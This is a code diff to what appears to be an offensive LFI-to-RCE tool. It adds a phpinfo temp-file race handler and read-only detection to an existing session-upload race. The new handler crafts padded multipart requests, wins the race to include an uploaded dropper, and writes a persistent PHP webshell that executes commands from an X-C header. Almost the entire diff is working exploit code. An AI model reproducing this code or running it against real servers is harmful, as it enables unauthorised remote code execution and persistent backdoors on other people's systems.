@@ -30,6 +30,7 @@ RCE_PRIORITY = [
     'pearcmd (install)',
     'session upload progress (no cleanup)',
     'session upload progress race',
+    'phpinfo race condition',
     'php://filter wrapper',
 ]
 
@@ -152,6 +153,9 @@ def _create_handler(config, http_client, finding, parts, inject_idx):
             config, http_client, finding, parts, inject_idx)
     elif tech == 'session upload progress race':
         return SessionRaceHandler(
+            config, http_client, finding, parts, inject_idx)
+    elif tech == 'phpinfo race condition':
+        return PhpinfoRaceHandler(
             config, http_client, finding, parts, inject_idx)
     elif tech == 'php://filter wrapper':
         return PhpFilterHandler(
@@ -721,8 +725,15 @@ class SessionRaceHandler(BaseRceHandler):
                 f'echo "{setup_marker}";'
                 f'?>')
 
-            won = self._race_to_include(dropper, setup_marker)
+            won = self._race_to_include(
+                dropper, setup_marker)
             if won == 'Q':
+                return False
+            if won == 'read_only':
+                self.logger.info(
+                    "session upload progress: target reads file "
+                    "content but does not execute PHP code "
+                    "(file_get_contents, not include)")
                 return False
             if not won:
                 continue
@@ -762,17 +773,22 @@ class SessionRaceHandler(BaseRceHandler):
         return self._extract_output(resp.body)
 
     def _race_to_include(self, php_code, marker):
+        read_only_flag = threading.Event()
         for attempt in range(1, self.MAX_RACE_ATTEMPTS + 1):
-            result = self._race_once(php_code, marker)
+            result = self._race_once(
+                php_code, marker, read_only_flag)
             if result == 'Q':
                 return 'Q'
+            if read_only_flag.is_set():
+                return 'read_only'
             if result:
                 self.logger.debug(
                     f"session race won on attempt {attempt}")
                 return True
         return False
 
-    def _race_once(self, php_code, marker):
+    def _race_once(self, php_code, marker,
+                    read_only_flag=None):
         cfg = self.config
         target = cfg.target.parsed_url
         boundary = f'BTteaLFI{random_string()}'
@@ -849,12 +865,15 @@ class SessionRaceHandler(BaseRceHandler):
         t.start()
         upload_started.wait(timeout=3)
 
-        result = self._parallel_include(marker)
+        result = self._parallel_include(
+            marker, php_code, read_only_flag)
         upload_done.wait(timeout=5)
         return result
 
-    def _parallel_include(self, marker):
+    def _parallel_include(self, marker, php_code='',
+                           read_only_flag=None):
         found = threading.Event()
+        php_tag = php_code if php_code else ''
 
         def lfi_worker():
             if found.is_set():
@@ -866,6 +885,10 @@ class SessionRaceHandler(BaseRceHandler):
                     return
                 if (resp and resp != ''
                         and marker in resp.body):
+                    if php_tag and php_tag in resp.body:
+                        if read_only_flag is not None:
+                            read_only_flag.set()
+                        return
                     found.set()
             except Exception:
                 pass
@@ -879,6 +902,314 @@ class SessionRaceHandler(BaseRceHandler):
             t.join(timeout=self.config.timeout + 2)
 
         return found.is_set()
+
+
+# ======================================================================
+# phpinfo() race condition handler
+# ======================================================================
+
+class PhpinfoRaceHandler(BaseRceHandler):
+    """OS-shell via phpinfo() temp file race condition.
+
+    Re-runs the phpinfo race with a dropper payload that writes a
+    persistent webshell to disk, then uses that webshell for all
+    subsequent commands.
+    """
+
+    SHELL_DIRS = ['/tmp', '/dev/shm', '/var/tmp']
+
+    def __init__(self, *args, **kwargs):
+        super().__init__(*args, **kwargs)
+        self._shell_name = f'bttea_os_{random_string()}.php'
+        self._shell_path = None
+
+    def setup(self):
+        from lib.techniques.race_condition import RaceConditionTechnique
+        from lib.target import ParsedURL
+
+        cfg = self.config
+        if not cfg.phpinfo:
+            self.logger.debug("phpinfo race: no --phpinfo URL")
+            return False
+
+        webshell_code = (
+            f'<?php echo"{self.prefix_marker}";'
+            f'passthru($_SERVER["HTTP_X_C"]);'
+            f'echo"{self.suffix_marker}";?>')
+        webshell_b64 = base64.b64encode(
+            webshell_code.encode()).decode()
+
+        setup_marker = random_string()
+
+        rc = RaceConditionTechnique(cfg, self.client)
+
+        for shell_dir in self.SHELL_DIRS:
+            shell_path = f'{shell_dir}/{self._shell_name}'
+            self.logger.debug(
+                f"writing webshell to {shell_path} via "
+                f"phpinfo race")
+
+            dropper = (
+                f'<?php '
+                f'file_put_contents("{shell_path}",'
+                f'base64_decode("{webshell_b64}"));'
+                f'echo "{setup_marker}";'
+                f'?>')
+
+            parsed = ParsedURL(cfg.phpinfo)
+            boundary = f'BTteaLFI{random_string()}'
+            body = rc._build_phpinfo_multipart(boundary, dropper)
+            body_bytes = body.encode()
+
+            uri = parsed.uri
+            query = parsed.query or ''
+            if query:
+                uri += '?' + query
+            pad = 'A' * rc.HEADER_PADDING
+
+            cookie_line = f'PHPSESSID=bttealfi; pad={pad}'
+            if cfg.target.cookie:
+                cookie_line = f'{cfg.target.cookie}; {cookie_line}'
+
+            extra_hdrs = ''
+            for i in range(rc.EXTRA_HEADERS):
+                extra_hdrs += f"X-Pad-{i}: {pad}\r\n"
+
+            headers = (
+                f"POST {uri}{'&' if query else '?'}pad={pad} "
+                f"HTTP/1.1\r\n"
+                f"Host: {parsed.netloc}\r\n"
+                f"Cookie: {cookie_line}\r\n"
+                f"Accept: {pad}\r\n"
+                f"Accept-Language: {pad}\r\n"
+                f"User-Agent: {pad}\r\n"
+                f"Pragma: {pad}\r\n"
+                f"Referer: http://{parsed.netloc}/{pad}\r\n"
+                f"Cache-Control: {pad}\r\n"
+                f"Accept-Charset: {pad}\r\n"
+                f"Accept-Encoding: {pad}\r\n"
+                f"{extra_hdrs}"
+                f"Content-Type: multipart/form-data; "
+                f"boundary={boundary}\r\n"
+                f"Content-Length: {len(body_bytes)}\r\n"
+                f"Connection: close\r\n"
+                f"\r\n"
+            )
+            req_bytes = headers.encode() + body_bytes
+
+            self.logger.debug(
+                "calibrating tmp_name offset for dropper...")
+            offset = rc._calibrate_offset(parsed, req_bytes)
+            if offset is None:
+                self.logger.debug(
+                    "could not find tmp_name in phpinfo response")
+                return False
+
+            won = self._race_dropper(
+                rc, parsed, req_bytes, offset, setup_marker,
+                dropper)
+            if won == 'Q':
+                return False
+            if not won:
+                continue
+
+            self._shell_path = shell_path
+            test_marker = random_string()
+            output = self.execute(f'echo {test_marker}')
+            if output and test_marker in output:
+                self.logger.debug(
+                    f"persistent webshell verified at {shell_path}")
+                return True
+            self._shell_path = None
+
+        self.logger.debug(
+            "failed to write persistent webshell via phpinfo race")
+        return False
+
+    def _race_dropper(self, rc, parsed, req_bytes, offset, marker,
+                       php_code=''):
+        max_attempts = self.config.race_count
+        concurrency = min(rc.RACE_CONCURRENCY, max_attempts)
+        found = threading.Event()
+        read_only_flag = threading.Event()
+        result_holder = [None]
+        attempt_counter = [0]
+        counter_lock = threading.Lock()
+
+        def worker():
+            while not found.is_set() and not read_only_flag.is_set():
+                with counter_lock:
+                    attempt_counter[0] += 1
+                    if attempt_counter[0] > max_attempts:
+                        return
+                r = self._race_once(
+                    rc, parsed, req_bytes, offset, marker,
+                    php_code, read_only_flag)
+                if r == 'Q':
+                    found.set()
+                    result_holder[0] = 'Q'
+                    return
+                if r:
+                    found.set()
+                    result_holder[0] = True
+                    return
+
+        threads = []
+        for _ in range(concurrency):
+            t = threading.Thread(target=worker, daemon=True)
+            t.start()
+            threads.append(t)
+        for t in threads:
+            while t.is_alive():
+                t.join(timeout=2)
+                if found.is_set() or read_only_flag.is_set():
+                    break
+            if found.is_set() or read_only_flag.is_set():
+                break
+
+        if result_holder[0] == 'Q':
+            return 'Q'
+        if read_only_flag.is_set():
+            self.logger.info(
+                "phpinfo race condition: target reads file "
+                "content but does not execute PHP code "
+                "(file_get_contents, not include)")
+            return False
+        if result_holder[0]:
+            self.logger.info(
+                f"phpinfo race condition: dropper delivered "
+                f"(won on attempt {attempt_counter[0]})")
+            return True
+        return False
+
+    def _race_once(self, rc, parsed, req_bytes, offset, marker,
+                    php_code='', read_only_flag=None):
+        cfg = self.config
+        target = cfg.target.parsed_url
+
+        lfi_conns = []
+        for _ in range(rc.LFI_THREADS):
+            try:
+                s = socket.create_connection(
+                    (target.domain, target.port),
+                    timeout=cfg.timeout)
+                if target.protocol == 'https':
+                    s = SSL_CONTEXT.wrap_socket(
+                        s, server_hostname=target.domain)
+                lfi_conns.append(s)
+            except (OSError, socket.timeout):
+                pass
+        if not lfi_conns:
+            return False
+
+        try:
+            phpinfo_conn = socket.create_connection(
+                (parsed.domain, parsed.port),
+                timeout=cfg.timeout)
+            try:
+                phpinfo_conn.setsockopt(
+                    socket.SOL_SOCKET, socket.SO_RCVBUF, 1024)
+            except OSError:
+                pass
+            if parsed.protocol == 'https':
+                phpinfo_conn = SSL_CONTEXT.wrap_socket(
+                    phpinfo_conn, server_hostname=parsed.domain)
+        except (OSError, socket.timeout):
+            for s in lfi_conns:
+                s.close()
+            return False
+
+        try:
+            phpinfo_conn.sendall(req_bytes)
+
+            read_target = offset + 512
+            data = b''
+            while len(data) < read_target:
+                try:
+                    chunk = phpinfo_conn.recv(
+                        read_target - len(data))
+                except (socket.timeout, OSError):
+                    break
+                if not chunk:
+                    break
+                data += chunk
+
+            tmp_name = rc._find_tmp_name(data)
+            if not tmp_name:
+                return False
+
+            lfi_req = rc._build_lfi_request(
+                tmp_name, self.parts, self.inject_idx,
+                self.finding.http_method)
+
+            return self._check_lfi(
+                lfi_conns, lfi_req, marker, php_code,
+                read_only_flag)
+        except KeyboardInterrupt:
+            return 'Q'
+        finally:
+            phpinfo_conn.close()
+            for s in lfi_conns:
+                try:
+                    s.close()
+                except OSError:
+                    pass
+
+    def _check_lfi(self, conns, lfi_req, marker,
+                    php_code='', read_only_flag=None):
+        found = threading.Event()
+        marker_b = marker.encode()
+        php_tag_b = php_code.encode() if php_code else b''
+
+        def worker(sock):
+            if found.is_set():
+                return
+            try:
+                sock.settimeout(3)
+                sock.sendall(lfi_req)
+                data = b''
+                while len(data) < 65536:
+                    chunk = sock.recv(4096)
+                    if not chunk:
+                        break
+                    data += chunk
+                    if marker_b in data:
+                        if php_tag_b and php_tag_b in data:
+                            if read_only_flag is not None:
+                                read_only_flag.set()
+                            return
+                        found.set()
+                        return
+            except (OSError, socket.timeout):
+                pass
+
+        threads = []
+        for sock in conns:
+            t = threading.Thread(target=worker, args=(sock,),
+                                 daemon=True)
+            t.start()
+            threads.append(t)
+        for t in threads:
+            t.join(timeout=5)
+        return found.is_set()
+
+    def cleanup(self):
+        if self._shell_path:
+            self.logger.debug(
+                f"removing webshell at {self._shell_path}")
+            self.execute(f'rm -f {self._shell_path}')
+
+    def execute(self, cmd):
+        if not self._shell_path:
+            return None
+        resp = self._send_lfi(
+            self._shell_path,
+            extra_headers={'X-C': cmd})
+        if resp == 'Q':
+            return 'Q'
+        if resp is None:
+            return None
+        return self._extract_output(resp.body)
 
 
 # ======================================================================
